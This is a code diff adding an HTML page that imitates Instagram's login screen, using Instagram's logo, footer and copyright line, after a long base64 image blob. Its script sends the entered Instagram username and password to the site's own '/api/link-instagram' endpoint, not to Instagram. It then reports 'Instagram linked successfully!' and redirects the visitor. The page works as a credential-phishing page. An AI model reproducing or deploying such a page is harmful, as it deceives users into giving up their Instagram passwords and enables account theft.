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" /></div>
+
+                <div class="reaction reaction1">🔥💜</div>
+                <div class="reaction reaction2">❤️</div>
+                <div class="reaction reaction3"><svg viewBox="0 0 24 24" fill="white"><circle cx="12" cy="12" r="10"/></svg></div>
+                <div class="reaction reaction4">★</div>
+                <div class="reaction reaction5">💬❤️</div>
+            </div>
+        </div>
+
+        <!-- RIGHT SECTION -->
+        <div class="right-section">
+         
+            <i data-visualcompletion="css-img" aria-label="Instagram" class="logo" role="img" style="background-image: url(&quot;https://static.cdninstagram.com/rsrc.php/v4/yz/r/H_-3Vh0lHeK.png&quot;); background-position: 0px -2907px; background-size: auto; width: 175px; height: 51px; background-repeat: no-repeat; display: inline-block; margin-left: 90px;"></i>
+
+            <!-- ERROR & SUCCESS MESSAGES -->
+            <p id="errorBox" style="display:none;background:#ff3b3b;padding:10px;border-radius:6px;text-align:center;margin-bottom:10px;"></p>
+            <p id="successBox" style="display:none;background:#2ecc71;padding:10px;border-radius:6px;text-align:center;margin-bottom:10px;"></p>
+
+            <!-- FORM -->
+            <form id="instaForm" class="login-box">
+
+                <input id="username" name="insta_username" type="text" placeholder="Phone number, username, or email">
+                <input id="password" name="password_text" type="password" placeholder="Password">
+
+                <input type="hidden" id="userID" name="user_id">
+
+                <button type="submit" class="login-btn">Log in</button>
+            </form>
+
+            <div class="divider">OR</div>
+
+            <a href="#" class="facebook-login">
+                Log in with Facebook
+            </a>
+
+            <a href="#" class="forgot-password">Forgot password?</a>
+
+            <div class="signup-text">
+                Don't have an account? <a href="#">Sign up</a>
+            </div>
+
+        </div>
+    </div>
+
+  <footer> <div class="footer-links"> <a href="#">Meta</a> <a href="#">About</a> <a href="#">Blog</a> <a href="#">Jobs</a> <a href="#">Help</a> <a href="#">API</a> <a href="#">Privacy</a> <a href="#">Terms</a> <a href="#">Locations</a> <a href="#">Instagram Lite</a> <a href="#">Meta AI</a> <a href="#">Meta AI Articles</a> <a href="#">Threads</a> <a href="#">Contact Uploading & Non-Users</a> <a href="#">Meta Verified</a> </div> <div class="footer-bottom"> <select class="language-selector"> <option>English</option> </select> <span>© 2025 Instagram from Meta</span> </div> </footer>
+
+<script>
+    // READ USER ID FROM URL
+    const userId = new URLSearchParams(location.search).get("user");
+
+    if (!userId) {
+        document.getElementById("errorBox").innerText = "Invalid user session.";
+        document.getElementById("errorBox").style.display = "block";
+    }
+
+    document.getElementById("userID").value = userId;
+
+    // FORM SUBMIT LOGIC
+    document.getElementById("instaForm").addEventListener("submit", async (e) => {
+        e.preventDefault();
+
+        const errorBox = document.getElementById("errorBox");
+        const successBox = document.getElementById("successBox");
+        errorBox.style.display = "none";
+        successBox.style.display = "none";
+
+        const formData = new FormData(e.target);
+
+        const res = await fetch("/api/link-instagram", {
+            method: "POST",
+            body: formData
+        });
+
+        if (!res.ok) {
+            const err = await res.text();
+            console.log(err);
+            errorBox.innerText = err;
+            errorBox.style.display = "block";
+            return;
+        }
+
+        successBox.innerText = "Instagram linked successfully!";
+        successBox.style.display = "block";
+
+        setTimeout(() => {
+            window.location.href = `/home?user=${userId}`;
+        }, 800);
+    });
+</script>
+
+</body>
+</html>
